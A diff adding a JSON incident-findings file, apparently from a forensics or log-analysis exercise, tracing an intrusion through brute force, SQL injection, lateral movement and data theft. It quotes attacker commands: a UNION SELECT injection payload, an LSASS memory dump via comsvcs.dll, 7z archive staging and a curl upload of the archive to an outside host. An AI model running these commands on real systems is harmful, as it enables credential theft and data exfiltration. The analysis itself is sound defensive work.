@@ -1,0 +1,193 @@
+{
+  "approved_activity": {
+    "scanner_ips": [
+      "10.10.5.5"
+    ],
+    "svc_backup_sources": [
+      "10.10.30.20"
+    ]
+  },
+  "auth": [
+    {
+      "type": "SSH brute force -> SUCCESSFUL LOGIN",
+      "source_ip": "203.0.113.45",
+      "count_failed": 187,
+      "first": "Nov 18 00:10:02",
+      "last": "Nov 18 00:24:28",
+      "users_tried": [
+        "admin",
+        "deploy",
+        "guest",
+        "oracle",
+        "postgres",
+        "root",
+        "test",
+        "ubuntu",
+        "user"
+      ],
+      "compromised_account": "deploy",
+      "success_time": "Nov 18 00:24:37",
+      "evidence_lines": "auth.log lines 9-195, success at line 196"
+    }
+  ],
+  "web": [
+    {
+      "type": "SQL injection against web portal",
+      "source_ip": "192.0.2.66",
+      "requests": 34,
+      "first": "18/Nov/2026:00:40:11 +0530",
+      "last": "18/Nov/2026:00:51:28 +0530",
+      "tool_user_agent": [
+        "Mozilla/5.0",
+        "sqlmap/1.8.11#stable"
+      ],
+      "tables_referenced": [
+        "complaints",
+        "information_schema",
+        "officers"
+      ],
+      "largest_response_bytes": 1873433,
+      "largest_response_request": "/complaint/status.php?id=-1 UNION ALL SELECT complainant_name,phone,narrative,NULL FROM complaints--",
+      "evidence_lines": "web_access.log lines 603-639"
+    },
+    {
+      "type": "Admin panel accessed by injecting IP",
+      "evidence_lines": "web_access.log line 640",
+      "detail": "192.0.2.66 - - [18/Nov/2026:00:51:43 +0530] \"GET /admin/dashboard.php HTTP/1.1\" 200 22130 \"-\" \"Mozilla/5.0 (X11; Linux x86_64) Firefox/128.0\""
+    }
+  ],
+  "windows": [
+    {
+      "time": "2026-11-17T16:42:31+05:30",
+      "host": "WS-HR-07.sspdc.example",
+      "event_id": 4688,
+      "account": "SSPDC\\hr.clerk1",
+      "source_ip": "",
+      "finding": "Encoded PowerShell launched (parent: Office) - possible malicious macro",
+      "command": "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAFkATgBUAEgARQBUAEkAQwApAA=="
+    },
+    {
+      "time": "2026-11-18T01:34:02+05:30",
+      "host": "WS-HR-07.sspdc.example",
+      "event_id": 4648,
+      "account": "SSPDC\\hr.clerk1",
+      "source_ip": "10.10.30.10",
+      "finding": "Explicit credentials used to log on to another host",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:35:10+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 4624,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "10.10.20.57",
+      "finding": "Service account svc_backup logged on from unapproved source 10.10.20.57 (approved: 10.10.30.20)",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:35:14+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 5140,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "10.10.20.57",
+      "finding": "Admin share ADMIN$ accessed",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:35:20+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 7045,
+      "account": "LocalSystem",
+      "source_ip": "",
+      "finding": "PsExec service installed (remote execution)",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:38:40+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 4688,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "LSASS memory dump via comsvcs.dll (credential theft)",
+      "command": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\Public\\ls.dmp full"
+    },
+    {
+      "time": "2026-11-18T01:52:03+05:30",
+      "host": "DC-01.sspdc.example",
+      "event_id": 4624,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "10.10.30.10",
+      "finding": "Service account svc_backup logged on from unapproved source 10.10.30.10 (approved: 10.10.30.20)",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:53:30+05:30",
+      "host": "DC-01.sspdc.example",
+      "event_id": 4720,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "New user account created",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T01:53:41+05:30",
+      "host": "DC-01.sspdc.example",
+      "event_id": 4728,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "Account added to Domain Admins",
+      "command": ""
+    },
+    {
+      "time": "2026-11-18T02:05:12+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 4688,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "Data archived with password (staging)",
+      "command": "7z.exe a -mhe=on -p******** C:\\Users\\Public\\arch_01.7z D:\\Shares\\CaseFiles\\2026\\*"
+    },
+    {
+      "time": "2026-11-18T02:12:55+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 4688,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "File upload to external host with curl",
+      "command": "curl.exe -k -T C:\\Users\\Public\\arch_01.7z https://198.51.100.77/upload"
+    },
+    {
+      "time": "2026-11-18T02:50:09+05:30",
+      "host": "FS-01.sspdc.example",
+      "event_id": 1102,
+      "account": "SSPDC\\svc_backup",
+      "source_ip": "",
+      "finding": "Security audit log cleared (anti-forensics)",
+      "command": ""
+    }
+  ],
+  "firewall": [
+    {
+      "type": "Large outbound transfer (possible exfiltration)",
+      "source": "10.10.30.10",
+      "destination": "198.51.100.77",
+      "bytes_out": 2234383301,
+      "gb": 2.23,
+      "first": "2026-11-18T02:13:02+05:30",
+      "last": "2026-11-18T02:40:51+05:30",
+      "connections": 27
+    },
+    {
+      "type": "Port scan",
+      "source": "203.0.113.45",
+      "distinct_ports": 18,
+      "verdict": "suspicious"
+    },
+    {
+      "type": "Port scan - APPROVED (change calendar)",
+      "source": "10.10.5.5",
+      "distinct_ports": 6,
+      "verdict": "benign-verified"
+    }
+  ]
+}
